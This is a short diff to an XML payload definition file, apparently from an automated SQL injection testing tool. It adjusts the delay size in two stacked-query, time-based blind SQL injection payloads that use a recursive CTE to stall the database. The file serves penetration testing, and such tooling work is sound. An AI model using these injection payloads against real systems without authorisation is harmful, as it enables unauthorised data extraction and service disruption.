@@ -572,9 +572,9 @@
         <risk>2</risk>
         <clause>1-8</clause>
         <where>1</where>
-        <vector>;SELECT (CASE WHEN ([INFERENCE]) THEN (WITH r(i) AS (SELECT 1 UNION ALL SELECT 1 FROM r LIMIT [SLEEPTIME]000000*5) SELECT COUNT(*) FROM r) ELSE [RANDNUM] END)</vector>
+        <vector>;SELECT (CASE WHEN ([INFERENCE]) THEN (WITH r(i) AS (SELECT 1 UNION ALL SELECT 1 FROM r LIMIT [SLEEPTIME]0000000) SELECT COUNT(*) FROM r) ELSE [RANDNUM] END)</vector>
         <request>
-            <payload>;SELECT (WITH r(i) AS (SELECT 1 UNION ALL SELECT 1 FROM r LIMIT [SLEEPTIME]000000*5) SELECT COUNT(*) FROM r)</payload>
+            <payload>;SELECT (WITH r(i) AS (SELECT 1 UNION ALL SELECT 1 FROM r LIMIT [SLEEPTIME]0000000) SELECT COUNT(*) FROM r)</payload>
             <comment>--</comment>
         </request>
         <response>
@@ -593,9 +593,9 @@
         <risk>2</risk>
         <clause>1-8</clause>
         <where>1</where>
-        <vector>;SELECT (CASE WHEN ([INFERENCE]) THEN (WITH r(i) AS (SELECT 1 UNION ALL SELECT 1 FROM r LIMIT [SLEEPTIME]000000*5) SELECT COUNT(*) FROM r) ELSE [RANDNUM] END)</vector>
+        <vector>;SELECT (CASE WHEN ([INFERENCE]) THEN (WITH r(i) AS (SELECT 1 UNION ALL SELECT 1 FROM r LIMIT [SLEEPTIME]0000000) SELECT COUNT(*) FROM r) ELSE [RANDNUM] END)</vector>
         <request>
-            <payload>;SELECT (WITH r(i) AS (SELECT 1 UNION ALL SELECT 1 FROM r LIMIT [SLEEPTIME]000000*5) SELECT COUNT(*) FROM r)</payload>
+            <payload>;SELECT (WITH r(i) AS (SELECT 1 UNION ALL SELECT 1 FROM r LIMIT [SLEEPTIME]0000000) SELECT COUNT(*) FROM r)</payload>
         </request>
         <response>
             <time>[DELAYED]</time>
